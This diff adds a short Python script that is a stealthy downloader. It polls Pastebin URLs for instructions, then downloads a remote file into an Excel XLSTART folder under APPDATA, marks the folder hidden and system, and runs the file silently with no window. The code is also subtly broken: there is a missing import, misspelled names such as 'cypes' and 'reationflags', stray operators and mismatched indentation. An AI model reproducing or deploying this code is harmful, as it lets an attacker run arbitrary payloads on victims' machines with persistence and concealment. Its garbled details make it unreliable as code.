@@ -1,0 +1,66 @@
+import os
+import requests
+import subprocess
+import ctypes
+import time
+
+ATTRIBUTE_HIDDEN = 0x02
+ATTRIBUTE_SYSTEM = 0x04
+
+Erl = "https://pastebin.com/raw/37M1qv3a" 
+adit = "https://pastebin.com/raw/AyhCP2ku"
+leno = "https://pastebin.com/raw/ys9R8QKD"
+
+path = urlparse(Erl).path
+ext = os.path.basename(path)
+filename, fe = os.path.splitext(ext)
+#
+
+check_interval = 60 * 60
+
+while True:
+    try:
+        response = requests.get(Erl, timeout=5)
+        data = response.json()
+        
+        target_url = data.get("url")
+
+        if target_url == "none":
+            time.sleep(check_interval)
+        else:
+            response = requests.get(adit, timeout=5)
+
+            data = response.json()
+            IN = data.get("file")
+
+            response = requests.get(leno, timeout=5)
+
+            data = response.json()
+            Doc = data.get("any_appdata_path")
+
+            HN_tw = os.path.join(os.environ['APPDATA'], "Windows", "Excel", "XLSTART", "KEYXL" )
+            if not os.path.exists(HN_tw):
+                os.makedirs(HN_tw)
+
+            jjq = ctypes.windll.kernel32.GetFileAttributesW(HN_tw)
+            cypes.windll.kernel32.SetFileAttributesW(HN_tw, jjq | ATTRIBUTE_HIDDEN | ATTRIBUTE_SYSTEM)
+
+            G_path = os.path.join(os.environ["APPDATA"], "Windows", "Excel", "XLSTART", "KEYXL", + IN)
+
+            if not os.path.exists(G_path):
+                response = requests.get(target_url)
+                with open(os.path.join(G_path, filename + fe), "wb") as file: 
+                file.write(response.content)
+
+                dir = os.path.join(os.environ["APPDATA"], "Windows", "Excel", "XLSTART", "KEYXL", + IN)
+             
+                LE = ctypes.windll.kernel32.GetFileAttributesW(dir) 
+                ctypes.windll.kernel32.SetFileAttributesW(dir, LE | ATTRIBUTE_HIDDEN | ATTRIBUTE_SYSTEM)
+
+                subprocess.Popen([dir],
+                    stdout=subprocess.DEVNULL,
+                    stderr=subprocess.DEVNULL,
+                    reationflags=subprocess.CREATE_NO_WINDOW)
+        break
+except:
+    time.sleep(1 * 60)
